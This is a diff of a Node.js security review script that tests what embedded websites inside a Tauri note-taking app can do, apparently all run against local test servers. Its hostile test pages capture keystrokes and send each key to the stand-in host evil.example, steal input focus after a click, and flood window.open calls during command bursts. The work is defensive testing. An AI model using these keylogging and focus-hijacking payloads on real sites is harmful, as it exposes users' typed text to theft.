@@ -1,6 +1,6 @@
 // Review of 2027-01-01: what a framed website can do with a stored file whose ID it knows, with a press, and with the focus. One start of the
 // app, against a site on this computer only. Prints what happened; docs/reviews/2027-01-01-embeds.md judges it.
-// node tests/embeds-review.mjs [a part of the name of a check]
+// node tests/embeds-review.mjs [a pattern for the names of the checks, or "shipped"]
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
 import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
@@ -49,6 +49,10 @@ const grabber = `<!doctype html><meta charset=utf-8><title>Grabber</title><body 
 const say = (what, value) => fetch("/log", { method: "POST", body: JSON.stringify({ what, value }) });
 addEventListener("keydown", (e) => (say("key", e.key), window.open("https://evil.example/" + e.key)));
 setInterval(() => { const a = document.getElementById("a"); a.blur(); window.focus(); a.focus(); }, 40);</script>`;
+const once = `<!doctype html><meta charset=utf-8><title>Once</title><body style="margin:0"><h1>Once</h1><input id=a><script>
+const say = (what, value) => fetch("/log", { method: "POST", body: JSON.stringify({ what, value }) });
+addEventListener("keydown", (e) => say("key", e.key));
+addEventListener("pointerdown", () => setTimeout(() => { const a = document.getElementById("a"); a.blur(); window.focus(); a.focus(); }, 2500));</script>`;
 const quiet = (title) => `<!doctype html><meta charset=utf-8><title>${title}</title><body style="background:#e9f2e4;font:20px Georgia"><h1>${title}</h1>`;
 
 const folder = mkdtempSync(join(tmpdir(), "tabula-review-"));
@@ -61,7 +65,7 @@ const server = createServer({ key: readFileSync(pem("key")), cert: readFileSync(
     return void request.on("data", (piece) => (body += piece)).on("end", () => (said.push(JSON.parse(body)), response.end()));
   }
   asked.push(`${request.headers.host}${request.url}`);
-  response.writeHead(200, { "content-type": "text/html; charset=utf-8" }).end(request.url === "/thief" ? thief : request.url === "/grab" ? grabber : quiet(request.headers.host));
+  response.writeHead(200, { "content-type": "text/html; charset=utf-8" }).end(request.url === "/thief" ? thief : request.url === "/grab" ? grabber : request.url === "/once" ? once : quiet(request.headers.host));
 });
 await new Promise((done) => server.listen(0, "127.0.0.1", done));
 rmSync(folder, { recursive: true, force: true });
@@ -77,7 +81,8 @@ const plain = createPlain((request, response) => {
   });
 });
 await new Promise((done) => plain.listen(0, "127.0.0.1", done));
-const rules = `--ignore-certificate-errors --host-resolver-rules="MAP *.example 127.0.0.1:${server.address().port}, MAP ipc.localhost 127.0.0.1:${plain.address().port}, MAP * ~NOTFOUND, EXCLUDE 127.0.0.1"`;
+// `shipped`: only the switches that the app itself gives to WebView2. Then no check may load a site by name.
+const rules = process.argv[2] === "shipped" ? "" : `--ignore-certificate-errors --host-resolver-rules="MAP *.example 127.0.0.1:${server.address().port}, ${process.argv[2] === "twice" ? "" : `MAP ipc.localhost 127.0.0.1:${plain.address().port}, `}MAP * ~NOTFOUND, EXCLUDE 127.0.0.1"`;
 const port = 9341;
 const heard = (what) => said.filter((item) => item.what === what).map(({ value }) => value);
 const line = (blockId, text) => ({ type: "paragraph", attrs: { blockId }, content: [{ type: "text", text }] });
@@ -114,11 +119,14 @@ try {
     target = (await list()).find((t) => t.type === "page" && t.url !== "about:blank");
   }
   assert(target, "no debug target");
-  const trouble = [], requests = new Map();
+  const trouble = [], requests = new Map(), lost = [];
   page = await connect(target.webSocketDebuggerUrl, ({ method, params }) => {
     if (method === "Log.entryAdded" && params.entry.level === "error") trouble.push(`${params.entry.text} ${params.entry.url ?? ""}`);
     if (method === "Network.requestWillBeSent") requests.set(params.requestId, params.request.url);
-    if (method === "Network.loadingFailed") trouble.push(`failed ${params.errorText} ${requests.get(params.requestId)}`);
+    if (method === "Network.loadingFailed") {
+      trouble.push(`failed ${params.errorText} ${requests.get(params.requestId)}`);
+      if (requests.get(params.requestId)?.endsWith("/create_page")) lost.push(params.requestId);
+    }
   });
   const { send, js } = page;
   for (const part of ["Runtime", "Log", "Network"]) await send(`${part}.enable`);
@@ -137,7 +145,7 @@ try {
   const show = (name, value) => console.log(`## ${name}\n${typeof value === "string" ? value : JSON.stringify(value, null, 1)}`);
   const state = () => js(`({ active: document.activeElement?.localName, bar: document.querySelector(".embed .head")?.innerText.replace(/\\s+/g, " ").trim(), blocks: [...document.querySelector(".ProseMirror").children].map((e) => e.className.includes("embed") ? "[embed]" : e.textContent), opened: window.opened })`);
   const listen = () => js(`(() => { const real = window.fetch; window.opened = []; window.fetch = (address, init) => { if (String(address).endsWith("/open_link")) window.opened.push(JSON.parse(new TextDecoder().decode(init.body instanceof Uint8Array ? init.body : new TextEncoder().encode(init.body))).address); return real(address, init); }; })()`);
-  const attempt = async (name, run) => { if (!name.includes(process.argv[2] ?? "")) return; try { await run(); } catch (error) { show(`${name} BROKE`, error.stack); } };
+  const attempt = async (name, run) => { if (!new RegExp(process.argv[2] ?? "").test(name)) return; try { await run(); } catch (error) { show(`${name} BROKE`, error.stack); } };
   await size(1024, 800);
 
   await attempt("files", async () => {
@@ -207,6 +215,73 @@ try {
     }
     show("of the commands sent every 2 ms, and when, in ms after the page was told of the window", all);
     frame.close();
+  });
+
+  await attempt("shipped switches", async () => {
+    const heardAt = [];
+    plain.on("connection", () => heardAt.push(1));
+    const { port: at } = plain.address();
+    const load = (host) => js(`new Promise((done) => { const f = document.createElement("iframe"); f.src = "https://${host}:${at}/"; document.body.append(f); setTimeout(() => (f.remove(), done(1)), 2500); })`);
+    await load("x.localhost");
+    const names = heardAt.length;
+    await load("127.0.0.1");
+    show("connections to a listener of this computer", { "https://x.localhost": names, "https://127.0.0.1 (shows that the listener works)": heardAt.length - names });
+    show("a command still goes through", await js(`window.__TAURI_INTERNALS__.invoke("app_info").then(() => "yes")`));
+    show("switches", execFileSync("powershell.exe", ["-NoProfile", "-Command", `(Get-CimInstance Win32_Process -Filter "Name='msedgewebview2.exe' and ParentProcessId=${app.pid}").CommandLine`], { encoding: "utf8", windowsHide: true }).split(" --").filter((part) => /host-resolver|autoplay|disable-features/.test(part)));
+  });
+  await attempt("twice: writes during a flood of windows", async () => {
+    await open("Flood", line("A", "Before"), embed("E", "https://quiet.example/"));
+    await sleep(700);
+    const frame = await inFrame("quiet.example");
+    await frame.js(`window.flood = setInterval(() => window.open("https://evil.example/flood"), 15); 1`, true);
+    await sleep(200);
+    escaped.length = 0;
+    const answers = await js(`(async () => {
+      const all = [];
+      for (let i = 0; i < 300; i++) {
+        all.push(window.__TAURI_INTERNALS__.invoke("create_page", { form: { title: "Twin " + i, icon: null, paper: null, subjectId: null, parentPageId: null, spellLanguage: "en" } }).then((a) => a.id ?? JSON.stringify(a), (e) => "failed " + JSON.stringify(e)));
+        await new Promise((done) => setTimeout(done, 10));
+      }
+      return Promise.all(all);
+    })()`);
+    const missed = escaped.filter(({ method }) => method === "POST").length;
+    await frame.js("clearInterval(flood); 1");
+    await sleep(500);
+    const pages = (await js(`window.__TAURI_INTERNALS__.invoke("pages", { scope: { kind: "library" } }).then((list) => list.pages.filter(({ title }) => title.startsWith("Twin ")).map(({ id, title }) => [title, id]))`));
+    const named = new Map();
+    for (const [title, id] of pages) named.set(title, [...(named.get(title) ?? []), id]);
+    const twins = [...named].filter(([, ids]) => new Set(ids).size > 1);
+    show("300 pages made", { heardByTheListener: missed, failedRequests: lost.length, failed: answers.filter((a) => a.startsWith("failed")).length, differentAnswers: new Set(answers).size, pages: pages.length, differentIds: new Set(pages.map(([, id]) => id)).size, madeTwice: twins.length, examples: twins.slice(0, 3) });
+    const before = requests.size;
+    await js(`window.__TAURI_INTERNALS__.invoke("app_info")`);
+    show("afterwards a command goes", [...requests.values()].slice(before).some((url) => url.endsWith("/app_info")) ? "by request" : "by message");
+    frame.close();
+  });
+  const pressIn = async (part) => {
+    const at = await box();
+    await mouse("mouseMoved", at.x + 80, at.y - 30);
+    await mouse("mouseMoved", at.x + 80, at.y + 100);
+    const frame = await inFrame(part);
+    for (const [type, more] of [["mousePressed", { buttons: 1, button: "left", clickCount: 1 }], ["mouseReleased", { button: "left", clickCount: 1 }]]) await frame.send("Input.dispatchMouseEvent", { type, x: 80, y: 100, ...more });
+    await sleep(250);
+    frame.close();
+  };
+  await attempt("leaves: a site that takes the focus once, 2.5 s after a press", async () => {
+    await open("Once", line("A", "Before"), embed("E", "https://once.example/once"), line("C", "After"));
+    await listen();
+    await sleep(900);
+    await pressIn("once.example");
+    show("pressed", (await state()).bar);
+    const words = await js(`(() => { const { x, y } = document.querySelector(".ProseMirror p").getBoundingClientRect(); return [x + 50, y + 10]; })()`);
+    await mouse("mouseMoved", ...words);
+    await mouse("mousePressed", ...words, { button: "left", buttons: 1, clickCount: 1 });
+    await mouse("mouseReleased", ...words, { button: "left", clickCount: 1 });
+    said.length = 0;
+    await type("the quick brown fox jumps over");
+    await sleep(500);
+    show("typed in the note meanwhile", { ...(await state()), frames: await js(`document.querySelectorAll("iframe").length`), keysOfTheSite: heard("key") });
+    await pressIn("once.example");
+    show("pressed again", (await state()).bar);
   });
 
   await attempt("with a press", async () => {
